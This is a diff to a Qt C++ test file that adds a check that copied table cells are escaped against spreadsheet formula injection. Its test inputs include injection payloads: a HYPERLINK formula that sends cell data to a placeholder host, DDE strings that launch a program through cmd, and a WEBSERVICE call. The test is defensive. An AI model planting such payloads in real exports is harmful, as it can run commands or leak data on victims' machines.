@@ -132,6 +132,7 @@ private Q_SLOTS:
     void cleanup();
 
     void csvQuotesAsRfc4180();
+    void aTableDoesNothingInASpreadsheet();
     void tableMenu_data() { addWays(); }
     void tableMenu();
     void htmlKeepsAlignmentSpansAndMarks();
@@ -257,7 +258,39 @@ void TestCopying::csvQuotesAsRfc4180()
     cell(1, 2, QStringLiteral(" @x"));
     QCOMPARE(table.csv(), QStringLiteral("\"a,b\",\"say \"\"x\"\"\",\"two\nlines\"\r\n=1+1,,\" @x\"\r\n"));
     QCOMPARE(table.plain(), QStringLiteral("a,b\tsay \"x\"\ttwo lines\n=1+1\t\t @x\n"));
-    QVERIFY(table.html(false).contains(QStringLiteral("<td colspan=\"2\">=1+1</td>")));
+    QVERIFY(table.html(false).contains(QStringLiteral("<td colspan=\"2\" style=\"mso-number-format:'\\@'\">=1+1</td>")));
+}
+
+// The document may be someone else's, and a spreadsheet runs a cell that
+// starts as a formula: one that could reach something is pasted as text.
+void TestCopying::aTableDoesNothingInASpreadsheet()
+{
+    const auto one = [](const QString &text) {
+        TableText table;
+        table.rows = table.cols = 1;
+        TableText::Cell cell;
+        cell.text = text;
+        table.cells.push_back(cell);
+        return table;
+    };
+    const QString asText = QStringLiteral("mso-number-format:'\\@'");
+    for (const char *const text : {"=HYPERLINK(\"http://x/?\"&A1)", "+cmd|' /C calc'!A0", "-2+cmd|' /C calc'!A0", "@SUM(A1:A9)",
+                                   " =WEBSERVICE(\"http://x\")", "='http://x/[a.xls]S'!A1"}) {
+        const TableText table = one(QLatin1String(text));
+        QVERIFY2(table.csv().startsWith(u'\'') || table.csv().startsWith(QLatin1String("\"'")), text);
+        QVERIFY2(table.html(false).contains(asText) && table.html(true).contains(asText), text);
+    }
+    // Words that look like one are only kept from being read as one.
+    for (const char *const text : {"--verbose", "=1+1", "@media", "-", "+x"}) {
+        QCOMPARE(one(QLatin1String(text)).csv(), QLatin1String(text) + QLatin1String("\r\n"));
+        QVERIFY2(one(QLatin1String(text)).html(false).contains(asText), text);
+        QVERIFY2(!one(QLatin1String(text)).html(true).contains(asText), text);
+    }
+    // Numbers stay numbers.
+    for (const char *const text : {"-5", "+3.25", "-4 %", "-$12", "-1.5e-3", "7 (of 9)", "a=f(x)", ""}) {
+        QCOMPARE(one(QLatin1String(text)).csv(), QLatin1String(text) + QLatin1String("\r\n"));
+        QVERIFY2(!one(QLatin1String(text)).html(false).contains(asText), text);
+    }
 }
 
 void TestCopying::tableMenu()
